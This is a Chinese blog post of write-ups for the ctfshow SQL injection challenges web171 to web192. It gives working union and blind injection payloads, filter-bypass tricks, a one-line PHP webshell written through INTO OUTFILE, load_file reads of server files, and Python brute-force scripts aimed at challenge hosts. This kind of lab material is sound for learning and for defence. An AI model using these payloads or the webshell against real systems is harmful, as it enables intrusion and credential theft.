@@ -1,0 +1,218 @@
+{
+  "title": "SQL注入ctfshow",
+  "date": "2025-05-07T23:29:21+08:00",
+  "lastmod": "2025-05-08T20:49:01+08:00",
+  "draft": false,
+  "url": "/2025/05/07/sql注入ctfshow/",
+  "wordpress_id": 470,
+  "wordpress_source": "https://sun1028.top/2025/05/07/sql%e6%b3%a8%e5%85%a5ctfshow/",
+  "description": "说在前面 回来复习复习，练习写脚本，温故知新嘛，最近学习感触也挺深的，到时候打算写个总结，MySQL要研究的东 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">说在前面</h1>
+<p class="wp-block-paragraph">回来复习复习，练习写脚本，温故知新嘛，最近学习感触也挺深的，到时候打算写个总结，MySQL要研究的东西还是很多的，同时实验室好多师傅也有来问我的，就想着回来再整理一下</p>
+<h1 class="wp-block-heading">web171</h1>
+<pre class="wp-block-preformatted">1' or 1=1--+<br/>即<br/>id='1' or 1=1--+'limit 1;</pre>
+<h1 class="wp-block-heading">web172</h1>
+<p class="wp-block-paragraph">万能密码不行了</p>
+<p class="wp-block-paragraph">去查表</p>
+<pre class="wp-block-preformatted">1' union select group_concat(table_name),2,3 from information_schema.tables where table_schema=database()--+</pre>
+<p class="wp-block-paragraph">直接上最后的</p>
+<pre class="wp-block-preformatted">1' union select password,2,3 from ctfshow_user2--+</pre>
+<h1 class="wp-block-heading">web173</h1>
+<p class="wp-block-paragraph">不能返回flag，把flag给ban了</p>
+<p class="wp-block-paragraph">可以用编码绕过</p>
+<p class="wp-block-paragraph">base64</p>
+<pre class="wp-block-preformatted">0' union select 1,to_base64(password),3 from ctfshow_user3 %23</pre>
+<p class="wp-block-paragraph">注意是to_base64哦</p>
+<p class="wp-block-paragraph">hex</p>
+<pre class="wp-block-preformatted">0' union select 1,hex(password),3 from ctfshow_user3 %23</pre>
+<p class="wp-block-paragraph">逆着读也OK</p>
+<pre class="wp-block-preformatted">0' union select reverse(password),2,3 from ctfshow_user3%23</pre>
+<p class="wp-block-paragraph">截断方法也可以</p>
+<pre class="wp-block-preformatted">0' union select substr(password,2),2,3 from ctfshow_user3%23</pre>
+<h1 class="wp-block-heading">web174</h1>
+<pre class="wp-block-preformatted">$sql = "select username,password from ctfshow_user4 where username !='flag' and id = '".$_GET['id']."' limit 1;";</pre>
+<pre class="wp-block-preformatted"> if(!preg_match('/flag|[0-9]/i', json_encode($ret))){<br/>      $ret['msg']='查询成功';<br/>    }</pre>
+<p class="wp-block-paragraph">加了个不准返回数字，用replace即可</p>
+<pre class="wp-block-preformatted">1' union select replace(replace(replace(replace(replace(replace(replace(replace(replace(replace(password,1,'A'),2,'B'),3,'C'),4,'D'),5,'E'),6,'F'),7,'G'),8,'H'),9,'I'),0,'J'),'b' from ctfshow_user4 where username='flag' %23</pre>
+<p class="wp-block-paragraph">替换脚本</p>
+<pre class="wp-block-preformatted"># 这是你拿到的被替换后的flag<br/>replaced_flag = "JDGdbbJf-cdDH-DDcF-acHJ-GFCDeCAGHAeB"<br/><br/># 建立映射表<br/>mapping = {<br/>    'A': '1',<br/>    'B': '2',<br/>    'C': '3',<br/>    'D': '4',<br/>    'E': '5',<br/>    'F': '6',<br/>    'G': '7',<br/>    'H': '8',<br/>    'I': '9',<br/>    'J': '0'<br/>}<br/><br/># 还原<br/>original_flag = ''.join(mapping.get(c, c) for c in replaced_flag)<br/>print(original_flag)</pre>
+<h1 class="wp-block-heading">web175</h1>
+<pre class="wp-block-preformatted">$sql = "select username,password from ctfshow_user5 where username !='flag' and id = '".$_GET['id']."' limit 1;";</pre>
+<pre class="wp-block-preformatted">//检查结果是否有flag<br/>    if(!preg_match('/[\x00-\x7f]/i', json_encode($ret))){<br/>      $ret['msg']='查询成功';<br/>    }</pre>
+<p class="wp-block-paragraph">ASCII码表范围内的字符都显示不出来了</p>
+<p class="wp-block-paragraph">可以用into outfile往里面写马</p>
+<p class="wp-block-paragraph">也可以打包出来</p>
+<pre class="wp-block-preformatted">?id=1' union select 1,'&lt;?php eval($_POST[1]);?&gt;' into outfile '/var/www/html/1.php'+--+</pre>
+<pre class="wp-block-preformatted">1' union select 1,group_concat(password) from ctfshow_user5 into outfile '/var/www/html/1.txt'--+</pre>
+<p class="wp-block-paragraph">法二：</p>
+<p class="wp-block-paragraph">盲注</p>
+<pre class="wp-block-preformatted"></pre>
+<h1 class="wp-block-heading">web176</h1>
+<p class="wp-block-paragraph">开始过滤了</p>
+<p class="wp-block-paragraph">查询语句</p>
+<pre class="wp-block-preformatted">//拼接sql语句查找指定ID用户<br/>$sql = "select id,username,password from ctfshow_user where username !='flag' and id = '".$_GET['id']."' limit 1;";</pre>
+<p class="wp-block-paragraph">fuzz过滤了select，大写绕过</p>
+<pre class="wp-block-preformatted">1' union SELECT database(),2,3--+<br/>1' union SELECT password,2,3 from ctfshow_user--+</pre>
+<p class="wp-block-paragraph">也可以直接用万能密码</p>
+<pre class="wp-block-preformatted">1' or 1=1--+</pre>
+<h1 class="wp-block-heading">web177</h1>
+<p class="wp-block-paragraph">过滤了空格</p>
+<p class="wp-block-paragraph">可以用/**/，%0a，%0c，%09，%a0等绕过</p>
+<pre class="wp-block-preformatted">1'/**/union/**/select/**/password,2,3/**/from/**/ctfshow_user%23</pre>
+<h1 class="wp-block-heading">web178</h1>
+<p class="wp-block-paragraph">绕过空格</p>
+<pre class="wp-block-preformatted">-1'%09union%09select%091,2,password%09from%09ctfshow_user%23</pre>
+<h1 class="wp-block-heading">web179</h1>
+<p class="wp-block-paragraph">绕过空格</p>
+<pre class="wp-block-preformatted">-1'union%0cselect%0c1,2,password%0cfrom%0cctfshow_user%23</pre>
+<h1 class="wp-block-heading">web180</h1>
+<p class="wp-block-paragraph">过滤了#和–，用’1’=’1来闭合后边</p>
+<pre class="wp-block-preformatted">union select 1, 2, group_concat(password) from ctfshow_user where '1'='1</pre>
+<h1 class="wp-block-heading">web181</h1>
+<p class="wp-block-paragraph">MySQL运算符优先级从高到低</p>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>优先级</th><th>运算符</th><th>说明</th></tr></thead><tbody><tr><td>1</td><td><code>BINARY</code>, <code>COLLATE</code></td><td>字符集转换或比较</td></tr><tr><td>2</td><td><code>-</code> (负号), <code>~</code> (按位取反), <code>!</code> (逻辑非), <code>+</code> (正号)</td><td>一元运算符</td></tr><tr><td>3</td><td><code>*</code>, <code>/</code>, <code>DIV</code>, <code>%</code>, <code>MOD</code></td><td>乘、除、整除、取余</td></tr><tr><td>4</td><td><code>+</code>, <code>-</code></td><td>加、减</td></tr><tr><td>5</td><td><code>&lt;&lt;</code>, <code>&gt;&gt;</code></td><td>位移</td></tr><tr><td>6</td><td><code>&amp;</code></td><td>按位与</td></tr><tr><td>7</td><td><code>^</code></td><td>按位异或</td></tr><tr><td>8</td><td><code>|</code></td><td></td></tr><tr><td>9</td><td><code>=</code>, <code>&lt;=&gt;</code>, <code>&gt;=</code>, <code>&gt;</code>, <code>&lt;=</code>, <code>&lt;</code>, <code>&lt;=&gt;</code>, <code>!=</code>, <code>&lt;&gt;, IS</code>, <code>IS NOT</code>, <code>IN</code>, <code>LIKE</code>, <code>REGEXP</code>, <code>BETWEEN</code>, <code>CASE</code></td><td>比较操作和逻辑测试</td></tr><tr><td>10</td><td><code>NOT</code></td><td>逻辑非</td></tr><tr><td>11</td><td><code>AND</code>, <code>&amp;&amp;</code></td><td>逻辑与</td></tr><tr><td>12</td><td><code>XOR</code></td><td>逻辑异或</td></tr><tr><td>13</td><td><code>OR</code>, `</td><td></td></tr><tr><td>14</td><td><code>=</code> (赋值符号，仅用于 <code>SET</code> 语句中)</td><td>赋值</td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">查询语句</p>
+<pre class="wp-block-preformatted">//拼接sql语句查找指定ID用户<br/>$sql = "select id,username,password from ctfshow_user where username !='flag' and id = '".$_GET['id']."' limit 1;";</pre>
+<p class="wp-block-paragraph">直接让他显示flag</p>
+<pre class="wp-block-preformatted">-1'||username='flag</pre>
+<p class="wp-block-paragraph"><strong>逻辑表达式的“或”短路</strong>：</p>
+<ul class="wp-block-list">
+<li>如果 <code>id = '-1'</code> 为 <code>false</code>，但 <code>username = 'flag'</code> 为 <code>true</code>，整个 <code>WHERE</code> 条件仍为 <code>true</code></li>
+</ul>
+<p class="wp-block-paragraph"><strong>注入点在字符串拼接中</strong>，攻击者通过提前闭合原始语句中的引号并追加自己的逻辑条件</p>
+<h1 class="wp-block-heading">web182</h1>
+<pre class="wp-block-preformatted">//拼接sql语句查找指定ID用户<br/>$sql = "select id,username,password from ctfshow_user where username !='flag' and id = '".$_GET['id']."' limit 1;";</pre>
+<p class="wp-block-paragraph">对flag进行了过滤</p>
+<p class="wp-block-paragraph">使用模糊匹配进行绕过</p>
+<pre class="wp-block-preformatted">1'||(username)regexp'f<br/>-1'||(username)like'fla_<br/>-1'||(username)like'fla_%</pre>
+<h2 class="wp-block-heading">like</h2>
+<p class="wp-block-paragraph">like查询俩模式：<code>_</code>和<code>%</code></p>
+<p class="wp-block-paragraph"><code>_</code>：表示匹配单个字符</p>
+<p class="wp-block-paragraph"><code>%</code>：匹配任意字符</p>
+<pre class="wp-block-preformatted">SELECT * FROM 表名 WHERE 列名 LIKE '匹配模式';</pre>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>通配符</th><th>说明</th><th>示例</th></tr></thead><tbody><tr><td><code>%</code></td><td>匹配任意数量的字符（包括0个）</td><td><code>'A%'</code>：以 A 开头</td></tr><tr><td><code>_</code></td><td>匹配单个任意字符</td><td><code>'A_'</code>：以 A 开头，后跟任意一个字符</td></tr><tr><td><code>[]</code></td><td>匹配括号内任意一个字符（SQL Server专用）</td><td><code>'[ab]%'</code>：以 a 或 b 开头</td></tr><tr><td><code>[^]</code></td><td>匹配不在括号中的字符（SQL Server专用）</td><td><code>'[^a]%'</code>：不以 a 开头</td></tr></tbody></table></figure>
+<h2 class="wp-block-heading">rlike和regexp</h2>
+<p class="wp-block-paragraph"><code>REGEXP</code> 是 SQL 中的正则匹配运算符</p>
+<pre class="wp-block-preformatted">SELECT * FROM 表名 WHERE 列名 RLIKE '正则表达式';<br/>-- 或者<br/>SELECT * FROM 表名 WHERE 列名 REGEXP '正则表达式';</pre>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>正则</th><th>说明</th></tr></thead><tbody><tr><td><code>.</code></td><td>任意单个字符</td></tr><tr><td><code>*</code></td><td>匹配前一个字符 0 次或多次</td></tr><tr><td><code>+</code></td><td>匹配前一个字符 1 次或多次</td></tr><tr><td><code>?</code></td><td>匹配前一个字符 0 次或 1 次</td></tr><tr><td><code>^</code></td><td>匹配字符串开头</td></tr><tr><td><code>$</code></td><td>匹配字符串结尾</td></tr><tr><td><code>[abc]</code></td><td>匹配 a、b 或 c 中的任一个</td></tr><tr><td><code>[a-z]</code></td><td>匹配任意小写字母</td></tr><tr><td><code>[^abc]</code></td><td>不匹配 a、b、c</td></tr><tr><td><code>|</code></td><td></td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">从<a href="https://fushuling.com/index.php/2023/04/07/sql%e6%b3%a8%e5%85%a5%e4%b8%80%e5%91%bd%e9%80%9a%e5%85%b3/">狗哥的文章</a>那看到了还有in和strcmp()使用方法</p>
+<h3 class="wp-block-heading">in</h3>
+<p class="wp-block-paragraph">相当于就是等号被 过滤的时候可以用in替代等号</p>
+<pre class="wp-block-preformatted">select * from sheet1 where 用户名="admin" and substr(user(),1,1) ='r'<br/>可以替换为<br/>select * from sheet1 where 用户名="admin" and substr(user(),1,1) in ('r')</pre>
+<h3 class="wp-block-heading">strcmp()</h3>
+<pre class="wp-block-preformatted">在 MySQL 中，strcmp(str1, str2) 是一个字符串比较函数，用于比较两个字符串的大小关系</pre>
+<p class="wp-block-paragraph">其返回值有三种</p>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>返回值</th><th>含义</th></tr></thead><tbody><tr><td>0</td><td><code>str1</code> 与 <code>str2</code> 完全相等</td></tr><tr><td>&lt; 0</td><td><code>str1</code> 小于 <code>str2</code>（按字典序）</td></tr><tr><td>&gt; 0</td><td><code>str1</code> 大于 <code>str2</code></td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">其中举个例子</p>
+<pre class="wp-block-preformatted">SELECT * FROM users WHERE strcmp(username, 'admin') = 0;<br/>等价于<br/>SELECT * FROM users WHERE username = 'admin';</pre>
+<p class="wp-block-paragraph">例子</p>
+<pre class="wp-block-preformatted">select * from sheet1 where 用户名="admin" and strcmp(ascii(substr(database(),1,1)),116)</pre>
+<p class="wp-block-paragraph">做了个判断，相当于是</p>
+<h1 class="wp-block-heading">web183</h1>
+<pre class="wp-block-preformatted">//拼接sql语句查找指定ID用户<br/>  $sql = "select count(pass) from ".$_POST['tableName'].";";</pre>
+<p class="wp-block-paragraph">返回逻辑</p>
+<pre class="wp-block-preformatted">//对传入的参数进行了过滤<br/>  function waf($str){<br/>    return preg_match('/ |\*|\x09|\x0a|\x0b|\x0c|\x0d|\xa0|\x00|\#|\x23|file|\=|or|\x7c|select|and|flag|into/i', $str);<br/>  }</pre>
+<p class="wp-block-paragraph">布尔盲注，看user_conunt回显1还是0</p>
+<p class="wp-block-paragraph">测试的语句</p>
+<pre class="wp-block-preformatted">tableName=(ctfshow_user)where(pass)regexp('ctfshow{813ft')</pre>
+<p class="wp-block-paragraph">我写的对应的小脚本：</p>
+<pre class="wp-block-preformatted">import requests<br/>url = 'http://89ddf549-8f15-4480-8bb9-fd0c8c697679.challenge.ctf.show/select-waf.php'<br/>dict= '1234567890qwertyuiopasdfghjklzxcvbnm{}-'<br/>flag = ''<br/><br/>for i in range(1, 45):  <br/>    for j in dict:<br/>        payload = {<br/>            'tableName': f"(ctfshow_user)where(pass)regexp('^ctfshow{flag + j}')"<br/>        }<br/>        res = requests.post(url, data=payload)<br/>        if 'user_count = 1' in res.text:<br/>            flag += j<br/>            print(f"[+] flag: {flag}")<br/>            break</pre>
+<p class="wp-block-paragraph">等号也过滤了还有or，先传ctfshow_user查询会看到有22条记录，一条数据</p>
+<p class="wp-block-paragraph">空格过滤了用括号可以替代，等号过滤了可以用like或者regexp，但是不区分大小写</p>
+<p class="wp-block-paragraph">正则注入，若匹配则返回1，不匹配返回0</p>
+<p class="wp-block-paragraph">用like也可以的</p>
+<p class="wp-block-paragraph">稍微改一下就可以，这边我改好了</p>
+<pre class="wp-block-preformatted">import requests<br/>url = 'http://89ddf549-8f15-4480-8bb9-fd0c8c697679.challenge.ctf.show/select-waf.php'<br/>dict= '1234567890qwertyuiopasdfghjklzxcvbnm{}-'<br/>flag = ''<br/><br/>for i in range(1, 45):<br/>    for j in dict:<br/>        payload = {<br/>            'tableName': f"(ctfshow_user)where(pass)like'ctfshow{flag+j}%'"<br/>        }<br/>        res = requests.post(url, data=payload)<br/>        if 'user_count = 1' in res.text:<br/>            flag += j<br/>            print(f"[+] flag: {flag}")<br/>            break</pre>
+<h1 class="wp-block-heading">web184</h1>
+<p class="wp-block-paragraph">查询语句</p>
+<pre class="wp-block-preformatted">//拼接sql语句查找指定ID用户<br/>  $sql = "select count(*) from ".$_POST['tableName'].";";</pre>
+<p class="wp-block-paragraph">逻辑返回</p>
+<pre class="wp-block-preformatted">//对传入的参数进行了过滤<br/>  function waf($str){<br/>    return preg_match('/\*|\x09|\x0a|\x0b|\x0c|\0x0d|\xa0|\x00|\#|\x23|file|\=|or|\x7c|select|and|flag|into|where|\x26|\'|\"|union|\`|sleep|benchmark/i', $str);<br/>  }</pre>
+<p class="wp-block-paragraph">看着也是盲注，过滤了引号，然后过滤了where可以用having替代，引号可以用十六进制绕过</p>
+<p class="wp-block-paragraph">利用group by分组，对查询结果分组</p>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>部分</th><th>含义</th></tr></thead><tbody><tr><td><code>SELECT COUNT(*)</code></td><td>查询每个分组的记录数量</td></tr><tr><td><code>FROM ctfshow_user</code></td><td>表名是 <code>ctfshow_user</code></td></tr><tr><td><code>GROUP BY pass</code></td><td>以 <code>pass</code> 字段的不同值进行分组</td></tr><tr><td><code>HAVING pass LIKE 0x63746673686f777b25</code></td><td>对分组结果筛选，仅保留 <code>pass</code> 值匹配该十六进制的记录</td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">对脚本改来改去，最后那个完成怎么也弄不出来，到_就停，要自己修改</p>
+<pre class="wp-block-preformatted">import requests<br/><br/>url = "http://51e55b80-cfbd-4aaf-8a97-1d43e03d1c40.challenge.ctf.show/select-waf.php"<br/>charset = "0123456789abcdefghijklmnopqrstuvwxyz-_{}"<br/>flag = "ctfshow{"<br/><br/>for i in range(1, 50):<br/>    for j in charset:<br/>        guess = flag + j + '%'<br/>        hex_guess = ''.join([hex(ord(c))[2:] for c in guess])<br/>        payload = f"ctfshow_user group by pass having pass like 0x{hex_guess}"<br/>        data = {'tableName': payload}<br/><br/>        try:<br/>            r = requests.post(url, data=data, timeout=5)<br/>        except requests.exceptions.RequestException:<br/>            print(f"[!] 网络请求失败，跳过 {j}")<br/>            continue<br/><br/>        if "$user_count = 1;" in r.text:<br/>            flag += j<br/>            print(f"[+] 当前进度：{flag}")<br/>            break<br/><br/>    if '}' in flag:<br/>        print(f"[+] 爆破完成：{flag}")<br/>        break</pre>
+<p class="wp-block-paragraph">看包神的连接绕过，又去翻了一下官方的文档</p>
+<p class="wp-block-paragraph">自己也来搞一搞，其中join就是</p>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>类型</th><th>描述</th></tr></thead><tbody><tr><td><strong>INNER JOIN</strong></td><td>返回两个表中满足连接条件的记录（交集）。</td></tr><tr><td><strong>LEFT JOIN</strong></td><td>返回左表中的所有记录，即使右表中没有匹配的记录（保留左表）。</td></tr><tr><td><strong>RIGHT JOIN</strong></td><td>返回右表中的所有记录，即使左表中没有匹配的记录（保留右表）。</td></tr><tr><td><strong>FULL OUTER JOIN</strong></td><td>返回两个表的并集，包含匹配和不匹配的记录。</td></tr><tr><td><strong>CROSS JOIN</strong></td><td>返回两个表的笛卡尔积，每条左表记录与每条右表记录进行组合。</td></tr><tr><td><strong>SELF JOIN</strong></td><td>将一个表与自身连接。</td></tr><tr><td><strong>NATURAL JOIN</strong></td><td>基于同名字段自动匹配连接的表。</td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">用于把来自两个或多个表的行结合起来，我也来一个图就好了</p>
+<figure class="wp-block-image"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/media/remote/a9a9e432f43fd4833ae38f9d.png"><img alt="img" class="lazyload lazyload-style-1" data-original="/media/remote/a9a9e432f43fd4833ae38f9d.png" decoding="async" loading="lazy" src="/media/remote/a9a9e432f43fd4833ae38f9d.png"/></div></figure>
+<pre class="wp-block-preformatted">inner join的语法：<br/>SELECT column1, column2, ...<br/>FROM table1<br/>JOIN table2 ON condition;<br/><br/>参数说明：<br/>column1, column2, ...：要选择的字段名称，可以为多个字段。如果不指定字段名称，则会选择所有字段<br/>table1：要连接的第一个表<br/>table2：要连接的第二个表<br/>condition：连接条件，用于指定连接方式</pre>
+<p class="wp-block-paragraph">内连接</p>
+<pre class="wp-block-preformatted">select count(*) from ctfshow_user a inner join ctfshow_user b on b.pass like 0x63746673686f777b25;</pre>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>部分</th><th>解释</th></tr></thead><tbody><tr><td><code>SELECT COUNT(*)</code></td><td>查询结果的总行数</td></tr><tr><td><code>FROM ctfshow_user a</code></td><td>定义表 a，是 <code>ctfshow_user</code></td></tr><tr><td><code>INNER JOIN ctfshow_user b</code></td><td>把同一张表再命名为 b，做自连接</td></tr><tr><td><code>ON b.pass LIKE 0x63746673686f777b25</code></td><td>连接条件：b 表中的 <code>pass</code> 字段满足指定匹配条件</td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">写过的脚本修改一下语句就可以用</p>
+<pre class="wp-block-preformatted">import requests<br/><br/>url = "http://c51545f0-eaa4-4a7b-97e9-e43bfb996773.challenge.ctf.show/select-waf.php"<br/>charset = "0123456789abcdefghijklmnopqrstuvwxyz-_{}"<br/>flag = "ctfshow{"<br/><br/>for i in range(1, 50):<br/>    for j in charset:<br/>        guess = flag + j + '%'<br/>        hex_guess = ''.join([hex(ord(c))[2:] for c in guess])<br/>        payload = f"ctfshow_user a inner join ctfshow_user b on b.pass like 0x{hex_guess}"<br/>        data = {'tableName': payload}<br/><br/>        try:<br/>            r = requests.post(url, data=data, timeout=5)<br/>        except requests.exceptions.RequestException:<br/>            print(f"[!] 网络请求失败，跳过 {j}")<br/>            continue<br/><br/>        if "$user_count = 22;" in r.text:<br/>            flag += j<br/>            print(f"[+] 当前进度：{flag}")<br/>            break<br/><br/>    if '}' in flag:<br/>        print(f"[+] 爆破完成：{flag}")<br/>        break</pre>
+<p class="wp-block-paragraph">但是注意返回记录测试是返回的22条记录</p>
+<h1 class="wp-block-heading">web185</h1>
+<p class="wp-block-paragraph">返回逻辑</p>
+<pre class="wp-block-preformatted">//对传入的参数进行了过滤<br/>  function waf($str){<br/>    return preg_match('/\*|\x09|\x0a|\x0b|\x0c|\0x0d|\xa0|\x00|\#|\x23|[0-9]|file|\=|or|\x7c|select|and|flag|into|where|\x26|\'|\"|union|\`|sleep|benchmark/i', $str);<br/>  }</pre>
+<p class="wp-block-paragraph">查询语句</p>
+<pre class="wp-block-preformatted">//拼接sql语句查找指定ID用户<br/>  $sql = "select count(*) from ".$_POST['tableName'].";";</pre>
+<p class="wp-block-paragraph">利用这个</p>
+<pre class="wp-block-preformatted">char(true + true + true) ≈ char(1 + 1 + 1) = char(3)<br/><br/>concat(char(...), char(...), ...) 可以拼接字符串</pre>
+<p class="wp-block-paragraph">其中这样做拼接就可以构造出字符串，可自定义def进行构造payload进行盲注爆破，自己一点点写出了脚本，哎，感觉自己写的爆的好慢啊！</p>
+<pre class="wp-block-preformatted">import requests<br/><br/>url = 'http://3684b802-0436-4002-8026-29bf0009fa5b.challenge.ctf.show/select-waf.php'<br/>payload = 'ctfshow_user group by pass having pass like(concat({}))'<br/>target = 'ctfshow{'<br/>dict='1234567890qwertyuiopasdfghjklzxcvbnm{-}'<br/><br/>def createNum(n):<br/>    num = 'true'<br/>    if n == 1:<br/>        return 'true'<br/>    else:<br/>        for i in range(n - 1):<br/>            num += "+true"<br/>        return num<br/><br/>def createStrNum(s):<br/>    return ','.join([f'chr({createNum(ord(c))})' for c in s])<br/><br/>for i in range(1,50):<br/>    for j in dict:<br/>        exp=payload.format(createStrNum(target+j+'%'))<br/>        r = requests.post(url, data={'tableName': exp})<br/>        if "$user_count = 0;" not in r.text:<br/>            target += j<br/>            print(f"[+]当前进度：{target}")<br/>            break<br/>        if j == '}':<br/>            print(f"[+] Flag 完成：{target}")<br/>            exit()<br/>            break</pre>
+<h1 class="wp-block-heading">web186</h1>
+<p class="wp-block-paragraph">上面的脚本仍然使用，嘻嘻</p>
+<p class="wp-block-paragraph">但是不知道为啥，最后我多跑出来几位，但是无影响</p>
+<h1 class="wp-block-heading">web187</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>$a = md5('ffifdyop',true);<br/>echo $a;<br/><br/>'or'6�]��!r,��b</pre>
+<pre class="wp-block-preformatted">admin/ffifdyop</pre>
+<p class="wp-block-paragraph">flag在api的响应中</p>
+<p class="wp-block-paragraph">至于原理有空再写上，偷个小懒</p>
+<h1 class="wp-block-heading">web188</h1>
+<p class="wp-block-paragraph">输入的密码经过intval函数后弱等于查询出的密码就可，所以如果真正的密码是字母我们就能用0等于成功，而用户名我们也可以用0，因为username一般是字符串，在mysql中字符串与数字进行比较的时候，以字母开头的字符串都会转换成数字0，所以where username = 0会把所有数据都查出来</p>
+<pre class="wp-block-preformatted">0<br/>0</pre>
+<p class="wp-block-paragraph">flag在响应里</p>
+<h1 class="wp-block-heading">web189</h1>
+<pre class="wp-block-preformatted">flag在api/index.php文件中</pre>
+<p class="wp-block-paragraph">返回逻辑</p>
+<pre class="wp-block-preformatted">  //用户名检测<br/>  if(preg_match('/select|and| |\*|\x09|\x0a|\x0b|\x0c|\x0d|\xa0|\x00|\x26|\x7c|or|into|from|where|join|sleep|benchmark/i', $username)){<br/>    $ret['msg']='用户名非法';<br/>    die(json_encode($ret));<br/>  }<br/><br/>  //密码检测<br/>  if(!is_numeric($password)){<br/>    $ret['msg']='密码只能为数字';<br/>    die(json_encode($ret));<br/>  }<br/><br/>  //密码判断<br/>  if($row['pass']==$password){<br/>      $ret['msg']='登陆成功';<br/>    }</pre>
+<h2 class="wp-block-heading">load_file()</h2>
+<p class="wp-block-paragraph"><code>load_file()</code> 是 MySQL 中的一个函数，用于读取服务器上的文件（注意不是客户端的）它能够从指定的文件路径读取文件内容，并将其作为字符串返回</p>
+<p class="wp-block-paragraph">username/password输入1/0显示查询失败</p>
+<p class="wp-block-paragraph">username/password输入0/0显示密码错误</p>
+<p class="wp-block-paragraph">说明存在布尔回显</p>
+<pre class="wp-block-preformatted">import requests<br/><br/>url = 'http://7bfa8664-a9df-4650-821c-075aacd3cc82.challenge.ctf.show/api/'<br/>flag = 'ctfshow{'<br/>dict = '1234567890qwertyuiopasdfghjklzxcvbnm-}_'<br/><br/>for i in range(1, 50):<br/>    for j in dict:<br/>        payload = "if((load_file('/var/www/html/api/index.php')regexp('{0}')),1,0)".format(flag + j)<br/>        data = {<br/>            'username': payload,<br/>            'password': 0<br/>        }<br/>        r = requests.post(url, data)<br/><br/>        if "\\u67e5\\u8be2\\u5931\\u8d25" in r.text:<br/>            flag += j<br/>            print(f"[+] Found: {flag}")<br/>            break<br/><br/>        if j == '}' in r.text:<br/>            print("[+] Flag end detected.")<br/>            exit()</pre>
+<h1 class="wp-block-heading">web190</h1>
+<p class="wp-block-paragraph">查询语句</p>
+<pre class="wp-block-preformatted"> $sql = "select pass from ctfshow_user where username = '{$username}'";</pre>
+<p class="wp-block-paragraph">密码依然是和数字弱类型比较</p>
+<p class="wp-block-paragraph">返回逻辑</p>
+<pre class="wp-block-preformatted"> //密码检测<br/>  if(!is_numeric($password)){<br/>    $ret['msg']='密码只能为数字';<br/>    die(json_encode($ret));<br/>  }<br/><br/>  //密码判断<br/>  if($row['pass']==$password){<br/>      $ret['msg']='登陆成功';<br/>    }<br/><br/>  //TODO:感觉少了个啥，奇怪</pre>
+<p class="wp-block-paragraph">盲注</p>
+<pre class="wp-block-preformatted">import requests<br/><br/>url = 'http://e83349e2-1193-487b-acb2-3991bd4e9025.challenge.ctf.show/api/'<br/>i = 0<br/>flag = ''<br/><br/>while True:<br/>    i += 1<br/>    head = 32<br/>    tail = 127<br/><br/>    while head + 1 &lt; tail:<br/>        mid = (head + tail) // 2<br/><br/>        #payload ="admin'and (ascii(substr((select database()),{0},1))&lt;{1})#".format(i,mid)<br/>        # payload = "admin'and (ascii(substr((select group_concat(table_name)from information_schema.tables where table_schema='ctfshow_web'),{0},1))&lt;{1})#".format(<br/>        #     i, mid)<br/>        # payload = "admin'and (ascii(substr((select group_concat(column_name)from information_schema.columns where table_name='ctfshow_fl0g'),{0},1))&lt;{1})#".format(<br/>        #     i, mid)<br/>        payload = "admin'and (ascii(substr((select f1ag from ctfshow_fl0g),{0},1))&lt;{1})#".format( i, mid)<br/>        data = {<br/>            'username': payload,<br/>            'password': 1<br/>        }<br/><br/>        r = requests.post(url, data=data)<br/><br/>        if '\\u5bc6\\u7801\\u9519\\u8bef' in r.text:<br/>            tail = mid<br/>        else:<br/>            head = mid<br/><br/>    if head != 32:<br/>        flag += chr(head)<br/>        print(f"[+] {flag}")<br/>    else:<br/>        break</pre>
+<h1 class="wp-block-heading">web191</h1>
+<p class="wp-block-paragraph">把ascii禁了，用ord即可，上题脚本稍微一改就可以</p>
+<pre class="wp-block-preformatted">import requests<br/><br/>url = 'http://e83349e2-1193-487b-acb2-3991bd4e9025.challenge.ctf.show/api/'<br/>i = 0<br/>flag = ''<br/><br/>while True:<br/>    i += 1<br/>    head = 32<br/>    tail = 127<br/><br/>    while head + 1 &lt; tail:<br/>        mid = (head + tail) // 2<br/><br/>        #payload ="admin'and (ord(substr((select database()),{0},1))&lt;{1})#".format(i,mid)<br/>        # payload = "admin'and (ord(substr((select group_concat(table_name)from information_schema.tables where table_schema='ctfshow_web'),{0},1))&lt;{1})#".format(<br/>        #     i, mid)<br/>        # payload = "admin'and (ord(substr((select group_concat(column_name)from information_schema.columns where table_name='ctfshow_fl0g'),{0},1))&lt;{1})#".format(<br/>        #     i, mid)<br/>        payload = "admin'and (ord(substr((select f1ag from ctfshow_fl0g),{0},1))&lt;{1})#".format( i, mid)<br/>        data = {<br/>            'username': payload,<br/>            'password': 1<br/>        }<br/><br/>        r = requests.post(url, data=data)<br/><br/>        if '\\u5bc6\\u7801\\u9519\\u8bef' in r.text:<br/>            tail = mid<br/>        else:<br/>            head = mid<br/><br/>    if head != 32:<br/>        flag += chr(head)<br/>        print(f"[+] {flag}")<br/>    else:<br/>        break</pre>
+<h1 class="wp-block-heading">web192</h1>
+<pre class="wp-block-preformatted">if(preg_match('/file|into|ascii|ord|hex/i', $username)){<br/>        $ret['msg']='用户名非法';<br/>        die(json_encode($ret));<br/>    }</pre>
+<p class="wp-block-paragraph">ord也被禁了，那就正常爆破就可</p>
